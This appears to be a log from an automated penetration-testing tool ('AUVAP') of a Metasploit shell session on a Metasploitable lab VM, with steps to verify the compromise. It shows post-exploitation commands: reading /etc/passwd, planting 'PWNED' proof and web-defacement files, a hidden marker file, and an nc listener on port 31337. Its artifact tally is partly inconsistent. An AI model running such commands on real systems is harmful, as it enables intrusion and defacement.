@@ -1,0 +1,157 @@
+MSF Session: 7
+Timestamp: 2025-12-01T15:18:45.863129
+
+=== POST-EXPLOITATION EVIDENCE (Session Type: shell) ===
+
+$ whoami
+msfadmin
+
+$ id
+uid=1000(msfadmin) gid=1000(msfadmin) groups=4(adm),20(dialout),24(cdrom),25(floppy),29(audio),30(dip),44(video),46(plugdev),107(fuse),111(lpadmin),112(admin),119(sambashare),1000(msfadmin)
+
+$ uname -a
+Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux
+
+$ pwd
+/home/msfadmin
+
+$ hostname
+metasploitable
+
+$ cat /etc/passwd | head -5
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/bin/sh
+bin:x:2:2:bin:/bin:/bin/sh
+sys:x:3:3:sys:/dev:/bin/sh
+sync:x:4:65534:sync:/bin:/bin/sync
+
+$ echo 'EXPLOITED BY AUVAP\nTimestamp: 2025-12-01T15:11:25.748566\nSession: 7\nTarget: 192.168.126.128' > /tmp/auvap_pwned_20251201_151125.txt
+[No output]
+
+$ cat /tmp/auvap_pwned_20251201_151125.txt
+EXPLOITED BY AUVAP\nTimestamp: 2025-12-01T15:11:25.748566\nSession: 7\nTarget: 192.168.126.128
+
+$ ls -la /tmp/auvap_pwned_20251201_151125.txt
+-rw-r--r-- 1 msfadmin msfadmin 95 2025-12-01 03:13 /tmp/auvap_pwned_20251201_151125.txt
+
+$ echo '<html><body><h1>PWNED BY AUVAP</h1><p>Exploit ID: AUVAP_7_20251201_151125</p><p>Time: 2025-12-01T15:11:25.748573</p></body></html>' > /var/www/html/PWNED_BY_AUVAP.html 2>/dev/null && echo 'Web flag created at /var/www/html/PWNED_BY_AUVAP.html' || true
+-bash: line 10: /var/www/html/PWNED_BY_AUVAP.html: No such file or directory
+
+$ echo '<html><body><h1>PWNED BY AUVAP</h1><p>Exploit ID: AUVAP_7_20251201_151125</p><p>Time: 2025-12-01T15:11:25.748575</p></body></html>' > /var/www/PWNED_BY_AUVAP.html 2>/dev/null && echo 'Web flag created at /var/www/PWNED_BY_AUVAP.html' || true
+-bash: line 11: /var/www/PWNED_BY_AUVAP.html: Permission denied
+
+$ echo '<html><body><h1>PWNED BY AUVAP</h1><p>Exploit ID: AUVAP_7_20251201_151125</p><p>Time: 2025-12-01T15:11:25.748576</p></body></html>' > /usr/share/nginx/html/PWNED_BY_AUVAP.html 2>/dev/null && echo 'Web flag created at /usr/share/nginx/html/PWNED_BY_AUVAP.html' || true
+-bash: line 12: /usr/share/nginx/html/PWNED_BY_AUVAP.html: No such file or directory
+
+$ echo '<html><body><h1>PWNED BY AUVAP</h1><p>Exploit ID: AUVAP_7_20251201_151125</p><p>Time: 2025-12-01T15:11:25.748577</p></body></html>' > /srv/http/PWNED_BY_AUVAP.html 2>/dev/null && echo 'Web flag created at /srv/http/PWNED_BY_AUVAP.html' || true
+-bash: line 13: /srv/http/PWNED_BY_AUVAP.html: No such file or directory
+
+$ echo 'AUVAP_7_20251201_151125' > /tmp/.auvap_7
+[No output]
+
+$ ls -la /tmp/.auvap_7
+-rw-r--r-- 1 msfadmin msfadmin 24 2025-12-01 03:15 /tmp/.auvap_7
+
+$ echo '[AUVAP] System compromised - Session 7 - 2025-12-01T15:11:25.748578' >> /var/log/auvap.log 2>/dev/null && echo 'Log entry created' || true
+-bash: line 16: /var/log/auvap.log: Permission denied
+
+$ mkdir -p /tmp/auvap_evidence_20251201_151125
+[No output]
+
+$ echo 'Session: 7' > /tmp/auvap_evidence_20251201_151125/session_info.txt
+[No output]
+
+$ echo 'Target: 192.168.126.128' >> /tmp/auvap_evidence_20251201_151125/session_info.txt
+[No output]
+
+$ echo 'Timestamp: 2025-12-01T15:11:25.748580' >> /tmp/auvap_evidence_20251201_151125/session_info.txt
+[No output]
+
+$ whoami > /tmp/auvap_evidence_20251201_151125/user.txt
+[No output]
+
+$ id >> /tmp/auvap_evidence_20251201_151125/user.txt
+[No output]
+
+$ uname -a > /tmp/auvap_evidence_20251201_151125/system.txt
+[No output]
+
+$ ls -la /tmp/auvap_evidence_20251201_151125
+total 28
+drwxr-xr-x 2 msfadmin msfadmin  4096 2025-12-01 03:17 .
+drwxrwxrwt 8 root     root     12288 2025-12-01 03:16 ..
+-rw-r--r-- 1 msfadmin msfadmin    73 2025-12-01 03:17 session_info.txt
+-rw-r--r-- 1 msfadmin msfadmin    89 2025-12-01 03:17 system.txt
+-rw-r--r-- 1 msfadmin msfadmin   199 2025-12-01 03:17 user.txt
+
+$ echo 'AUVAP_PROOF' | nc -l -p 31337 2>/dev/null &
+[No output]
+=== END EVIDENCE ===
+
+======================================================================
+PROOF OF EXPLOITATION VALIDATION: 3/6 artifacts created
+======================================================================
+✅ Proof File Created
+✅ Proof File Readable
+❌ Web Flag Created
+✅ Backdoor Marker Created
+❌ Log Entry Created
+❌ Proof Directory Created
+======================================================================
+✅ EXPLOITATION CONFIRMED: At least one verifiable artifact created!
+
+╔══════════════════════════════════════════════════════════════════╗
+║           PROOF OF EXPLOITATION - MANUAL VERIFICATION            ║
+╚══════════════════════════════════════════════════════════════════╝
+
+Target: 192.168.126.128
+
+🔍 HOW TO VERIFY EXPLOITATION:
+
+1. SSH to the target (if credentials known):
+   ssh user@192.168.126.128
+
+2. Check for proof files:
+
+   • proof_file:
+     cat /tmp/auvap_pwned_20251201_151125.txt
+     ls -la /tmp/auvap_pwned_20251201_151125.txt
+
+   • web_flag:
+     cat /var/www/html/PWNED_BY_AUVAP.html
+     ls -la /var/www/html/PWNED_BY_AUVAP.html
+
+   • backdoor_marker:
+     cat /tmp/.auvap_7
+     ls -la /tmp/.auvap_7
+
+   • log_file:
+     cat /var/log/auvap.log
+     ls -la /var/log/auvap.log
+
+   • proof_directory:
+     cat /tmp/auvap_evidence_20251201_151125
+     ls -la /tmp/auvap_evidence_20251201_151125
+
+   • network_proof:
+     cat Port 31337 (if nc available)
+     ls -la Port 31337 (if nc available)
+
+3. Look for web flags:
+   curl http://192.168.126.128/PWNED_BY_AUVAP.html
+   OR open in browser: http://192.168.126.128/PWNED_BY_AUVAP.html
+
+4. Check for processes:
+   ps aux | grep auvap
+
+5. Check for network listeners:
+   netstat -tuln | grep 31337
+   OR: nc 192.168.126.128 31337
+
+6. Search entire system:
+   find /tmp -name "auvap*" -ls
+   find / -name "*AUVAP*" 2>/dev/null
+
+╔══════════════════════════════════════════════════════════════════╗
+║ If you can see ANY of these artifacts, exploitation is PROVEN!  ║
+╚══════════════════════════════════════════════════════════════════╝
